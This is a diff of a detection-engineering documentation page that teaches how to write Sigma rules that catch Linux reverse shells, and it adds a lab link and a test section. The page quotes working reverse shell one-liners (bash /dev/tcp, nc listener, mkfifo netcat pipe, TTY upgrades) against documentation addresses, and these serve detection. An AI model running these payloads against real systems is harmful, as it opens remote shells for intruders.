@@ -9,17 +9,24 @@ Source: https://detection.studio/docs/deeper/reverse-shells
 > 2. Add a process rule for the wrapped forms (`bash -c`, `nc -e`, `python -c`, `socat exec:`) built from what every variant of each payload shares.
 > 3. Exclude container health checks that use `/dev/tcp` in a [filter file](https://detection.studio/docs/filtering) by destination instead of command line.
 
+## Logs to collect
+
+| Log | Setting |
+| --- | --- |
+| Linux process creation | Sysmon for Linux event 1, auditd `execve` rules, or an EDR sensor |
+| Linux network connections | Sysmon for Linux event 3, or an EDR sensor |
+
 ## Shell redirection leaves no process
 
 A web shell or a command injection bug gives an attacker one command at a time. The first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` isn't a file at all. Bash itself opens the socket when it sees that path in a redirection. Bash starts no process with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
 
 The process rule only sees the payload when something wraps it. Most exploits do. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`. That wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case. Deploy the two together.
 
-## The broken process rule
+## Matching the command line
 
 The rule below combines the logic of three SigmaHQ rules: [Suspicious Reverse Shell Command Line](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shell_susp_rev_shells.yml), [Potential Netcat Reverse Shell Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_netcat_reverse_shell.yml) and [Python Reverse Shell Execution Via PTY And Socket Modules](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_reverse_shell.yml). Each was written against a known payload, and the test events come from an attacker who varies theirs.
 
-```sigma live exercise targets="splunk,esql,kusto@microsoft_xdr" focus="6-25"
+```sigma live exercise focus="6-25"
 title: Reverse shell command line
 logsource:
   product: linux
@@ -65,9 +72,10 @@ Four of the attacker's six commands get through. Before reading on, try to rewri
 
 ## The fixed process rule
 
-Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
+> [!SUCCESS]- Show the answer
+> Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
 
-```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-57"
+```sigma live focus="7-57"
 title: Reverse shell command line
 id: 4e9a2c71-5b8d-4f36-a0c2-7d1e3b6f9a52
 logsource:
@@ -151,11 +159,14 @@ The last group looks at the shell from the other end. Perl, PHP and Python paylo
 
 The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
 
+> [!TIP] Run it in the lab
+> [The reverse shell test in the lab](https://detection.studio/?lab=reverse-shell) runs four commands in a Linux guest in your browser and grades this rule on the process events built from auditd's `EXECVE` records. Its third step repeats the redirection inside a script, where the running shell opens the socket and you get no command line to match.
+
 ## Shells that open sockets
 
 SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that isn't to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, which supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`. It can stay out.
 
-```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-15"
+```sigma live focus="7-15"
 title: Shell opened a network connection
 id: 7b3d5f08-1c6e-4a92-8e47-0d2c9f5a3b16
 logsource:
@@ -209,6 +220,18 @@ Both rules belong at high, with the network rule paging from internet-facing hos
 The first thing most operators do with a raw shell is upgrade it to a TTY, so `su`, `sudo` and editors work. The usual commands are `python3 -c 'import pty; pty.spawn("/bin/sh")'` and `/usr/bin/script -qc /bin/bash /dev/null`, followed by `stty raw -echo` on their side. The upgrade starts a new process even when the payload was typed into an existing shell, which gives you a process event for the case the command-line rule misses. SigmaHQ's Python Spawning Pretty TTY rule catches the Python form, and Interactive Bash Suspicious Children catches it under `bash -i`.
 
 Relay tools take the attacker's address out of the picture. Microsoft's November 2026 write-up on GSocket describes web server intrusions where `gs-netcat` and the operator both connect outbound to the public Global Socket relay network. In Microsoft's words, there is "no threat actor-owned IP address or domain to block". The shell's parent is `gs-netcat`, which holds the relay connection, so expect the network rule above to stay quiet. Hunt for `gs-netcat` process names, staging under `/dev/shm/.gs-`, and connections to `gsocket.io`. Add `/gs-netcat` to `selection_interactive_parent` once you know the binary names on your hosts.
+
+## Prevention and testing
+
+Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect. The [egress page](https://detection.studio/docs/deeper/egress) covers the system tools that still reach out.
+
+To test, send a shell to an address with no host behind it. `timeout` ends it after three seconds.
+
+```bash
+timeout 3 bash -c 'bash -i >& /dev/tcp/192.0.2.10/4444 0>&1'
+```
+
+The process rule should alert on the `/dev/tcp/` command line. The network rule alerts too if your sensor records attempts as well as completed connections.
 
 ## Sigma rules on GitHub
 
